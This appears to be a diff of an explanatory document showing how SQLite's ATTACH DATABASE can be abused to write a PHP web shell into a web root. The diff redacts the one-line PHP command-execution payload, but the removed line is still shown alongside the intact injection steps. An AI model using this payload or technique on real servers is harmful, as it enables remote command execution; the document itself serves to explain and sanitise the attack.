@@ -89,7 +89,7 @@ This snippet shows how an attacker could abuse SQLite's `ATTACH DATABASE` featur
 ```sql
 ATTACH DATABASE '/var/www/shell.php' AS shell;
 CREATE TABLE shell.pwn (dataz text);
-INSERT INTO shell.pwn (dataz) VALUES ('<?php system($_GET["cmd"]); ?>');--
+INSERT INTO shell.pwn (dataz) VALUES ('[PHP_EXEC_SNIPPET_REDACTED]');--
 ```
 
 First, it tells SQLite to "treat" a PHP file as a writable SQLite database. Then it creates a table inside that file (which is actually the future web-shell). Finally it writes malicious PHP code into the file.
